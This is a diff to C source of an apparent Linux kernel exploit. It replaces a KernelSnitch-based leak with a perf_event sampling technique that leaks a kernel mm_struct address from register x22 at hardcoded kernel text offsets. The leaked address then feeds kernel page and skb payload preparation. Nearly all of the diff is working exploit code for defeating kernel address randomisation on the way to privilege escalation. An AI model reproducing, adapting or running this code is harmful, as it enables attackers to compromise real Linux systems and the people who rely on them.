@@ -1,6 +1,7 @@
 #include "common.h"
 #include "runtime_struct_offsets.h"
 #include "kernelsnitch/kernelsnitch.h"
+#include <linux/perf_event.h>
 
 static struct kernelsnitch_shared_state *ks;
 static size_t mm_objs_per_slab;
@@ -407,12 +408,172 @@ pid_t clone_child(void) {
   return child;
 }
 
+#define PERF_MM_RING_PAGES 32
+#define PERF_MM_BATCH 64
+#define PERF_MM_MAX_ITERS 200000
+#define PERF_MM_CAND_MAX 4
+#define K419_MUNMAP_X22_START 0x28d160ULL /* x22=current->mm loaded at +0x3c */
+#define K419_MUNMAP_X22_END   0x28d1c0ULL /* x22 restored from stack at +0xa0 */
+
+struct perf_mm_cand {
+  uintptr_t mm;
+  int votes;
+};
+
+static void perf_ring_read(void *dst, const unsigned char *ring, size_t ring_sz,
+                           uint64_t pos, size_t len) {
+  size_t off = (size_t)(pos % ring_sz);
+  size_t first = ring_sz - off;
+  if (first > len) first = len;
+  memcpy(dst, ring + off, first);
+  if (first < len) memcpy((unsigned char *)dst + first, ring, len - first);
+}
+
+static void perf_scan_mm_samples(const unsigned char *ring, size_t ring_sz,
+                                 uint64_t head, uint64_t *tailp,
+                                 uintptr_t win_lo, uintptr_t win_hi,
+                                 struct perf_mm_cand *cands, int *nc) {
+  uint64_t tail = *tailp;
+  while (tail < head) {
+    struct perf_event_header hdr;
+    if (head - tail < sizeof(hdr)) break;
+    perf_ring_read(&hdr, ring, ring_sz, tail, sizeof(hdr));
+    if (hdr.size < sizeof(hdr) || hdr.size > 4096 ||
+        hdr.size > head - tail)
+      break;
+    if (hdr.type == PERF_RECORD_SAMPLE &&
+        hdr.size >= sizeof(hdr) + 3 * sizeof(uint64_t)) {
+      uint64_t vals[3];
+      perf_ring_read(vals, ring, ring_sz, tail + sizeof(hdr), sizeof(vals));
+      uintptr_t ip = (uintptr_t)vals[0];
+      uintptr_t mm = (uintptr_t)vals[2];
+      if (ip >= win_lo && ip < win_hi && (mm & 7) == 0 && is_direct_ptr(mm)) {
+        int i;
+        for (i = 0; i < *nc; i++) {
+          if (cands[i].mm == mm) {
+            cands[i].votes++;
+            break;
+          }
+        }
+        if (i == *nc && *nc < PERF_MM_CAND_MAX) {
+          cands[*nc].mm = mm;
+          cands[*nc].votes = 1;
+          (*nc)++;
+        }
+      }
+    }
+    tail += hdr.size;
+  }
+  *tailp = tail;
+}
+
+static uintptr_t leak_mm_via_perf(void) {
+  struct perf_event_attr pe;
+  memset(&pe, 0, sizeof(pe));
+  pe.type = PERF_TYPE_SOFTWARE;
+  pe.size = sizeof(pe);
+  pe.config = PERF_COUNT_SW_CPU_CLOCK;
+  pe.sample_period = 60;
+  pe.sample_type = PERF_SAMPLE_IP | PERF_SAMPLE_REGS_INTR;
+  pe.sample_regs_intr = 1ULL << 22; /* x22 only */
+  pe.disabled = 1;
+  pe.wakeup_events = 64;
+  pe.exclude_user = 1;
+  pe.exclude_hv = 1;
+  pe.exclude_idle = 1;
+
+  errno = 0;
+  int fd = (int)syscall(__NR_perf_event_open, &pe, 0, -1, -1, 0);
+  if (fd < 0) {
+    pr_warning("perf mm leak open failed errno=%d\n", errno);
+    return 0;
+  }
+
+  size_t ring_sz = PERF_MM_RING_PAGES * PAGE_SIZE;
+  void *map = mmap(NULL, ring_sz + PAGE_SIZE, PROT_READ | PROT_WRITE,
+                   MAP_SHARED, fd, 0);
+  if (map == MAP_FAILED) {
+    pr_warning("perf mm leak mmap failed errno=%d\n", errno);
+    close(fd);
+    return 0;
+  }
+
+  volatile struct perf_event_mmap_page *meta = map;
+  const unsigned char *ring = (const unsigned char *)map + PAGE_SIZE;
+  uintptr_t win_lo = text_addr(KIMAGE_TEXT_BASE + K419_MUNMAP_X22_START);
+  uintptr_t win_hi = text_addr(KIMAGE_TEXT_BASE + K419_MUNMAP_X22_END);
+  struct perf_mm_cand cands[PERF_MM_CAND_MAX];
+  int nc = 0;
+  uint64_t tail = 0;
+  uintptr_t result = 0;
+  memset(cands, 0, sizeof(cands));
+
+  ioctl(fd, PERF_EVENT_IOC_RESET, 0);
+  ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
+  for (int i = 0; i < PERF_MM_MAX_ITERS && !result; i++) {
+    syscall(SYS_munmap, 0, 0);
+    if ((i + 1) % PERF_MM_BATCH) continue;
+    uint64_t head = meta->data_head;
+    __sync_synchronize();
+    perf_scan_mm_samples(ring, ring_sz, head, &tail, win_lo, win_hi,
+                         cands, &nc);
+    __sync_synchronize();
+    meta->data_tail = tail;
+    for (int c = 0; c < nc; c++) {
+      if (cands[c].votes >= 2) {
+        result = cands[c].mm;
+        break;
+      }
+    }
+  }
+  ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
+
+  if (!result) {
+    uint64_t head = meta->data_head;
+    __sync_synchronize();
+    perf_scan_mm_samples(ring, ring_sz, head, &tail, win_lo, win_hi,
+                         cands, &nc);
+    __sync_synchronize();
+    meta->data_tail = tail;
+    int best = -1;
+    for (int c = 0; c < nc; c++) {
+      if (best < 0 || cands[c].votes > cands[best].votes) best = c;
+    }
+    if (best >= 0 && cands[best].votes >= 2) result = cands[best].mm;
+  }
+
+  munmap(map, ring_sz + PAGE_SIZE);
+  close(fd);
+  return result;
+}
+
 pid_t clone_leak_child(void) {
+  int p[2];
+  SYSCHK(pipe(p));
   pid_t child = SYSCHK(syscall(SYS_clone, SIGCHLD, NULL, NULL, NULL, 0));
   if (child == 0) {
-    kernelsnitch_find_collisions(ks);
-    exit(0);
+    close(p[0]);
+    SYSCHK(prctl(PR_SET_PDEATHSIG, SIGKILL));
+    if (getppid() == 1) {
+      _exit(0);
+    }
+    uintptr_t leaked = leak_mm_via_perf();
+    ssize_t n = write(p[1], &leaked, sizeof(leaked));
+    (void)n;
+    close(p[1]);
+    for (;;) {
+      pause();
+    }
   }
+  close(p[1]);
+  uintptr_t leaked = 0;
+  ssize_t got;
+  do {
+    got = read(p[0], &leaked, sizeof(leaked));
+  } while (got < 0 && errno == EINTR);
+  if (got != (ssize_t)sizeof(leaked)) leaked = 0;
+  close(p[0]);
+  last_mm_struct = leaked;
   return child;
 }
 
@@ -679,10 +840,6 @@ uintptr_t prepare_kernel_page(int payload_mode) {
     spray_ctx.memfds[i] = open_memfd(spray_ctx.childs[i]);
   }
 
-  int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
-  ks = kernelsnitch_setup(
-      MM_STRUCT_SZ, MM_ORDER, cpu_count, KSNITCH_COLLISIONS, 0, 0);
-
   for (size_t i = 0; i < pre_ctx.mm_cnt; i++) {
     pre_ctx.childs[i] = clone_child();
   }
@@ -708,26 +865,11 @@ uintptr_t prepare_kernel_page(int payload_mode) {
   for (size_t i = 0; i < spray_ctx.mm_cnt; i++) {
     kill_child(spray_ctx.childs[i]);
   }
-  SYSCHK(waitpid(child_leak, NULL, 0));
+  kill_child(child_leak);
 
-  if (!kernelsnitch_found_collisions(ks)) {
-    pr_warning("KernelSnitch collision finding failed\n");
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
-    for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
-      kill_child(prepare_ctx.childs[i]);
-    }
-    cleanup_page_prepare_state();
-    return 0;
-  }
-
-  kernelsnitch_bruteforce(ks);
-  uintptr_t leaked = ks->mm_struct;
-  last_mm_struct = leaked;
-  if (leaked == (uintptr_t)-1) {
-    pr_warning("KernelSnitch mm_struct leak failed\n");
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
+  uintptr_t leaked = last_mm_struct;
+  if (!leaked) {
+    pr_warning("perf mm_struct leak failed\n");
     for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
       kill_child(prepare_ctx.childs[i]);
     }
@@ -737,8 +879,6 @@ uintptr_t prepare_kernel_page(int payload_mode) {
 
   uintptr_t base = leaked & ~(ORDER3_SIZE - 1);
   if (!prepare_skb_payload(base, payload_mode)) {
-    kernelsnitch_cleanup(ks);
-    ks = NULL;
     for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
       kill_child(prepare_ctx.childs[i]);
     }
@@ -801,8 +941,6 @@ uintptr_t prepare_kernel_page(int payload_mode) {
       break;
     }
   }
-  kernelsnitch_cleanup(ks);
-  ks = NULL;
 
   for (size_t i = 0; i < prepare_ctx.mm_cnt; i++) {
     SYSCHK(close(prepare_ctx.memfds[i]));
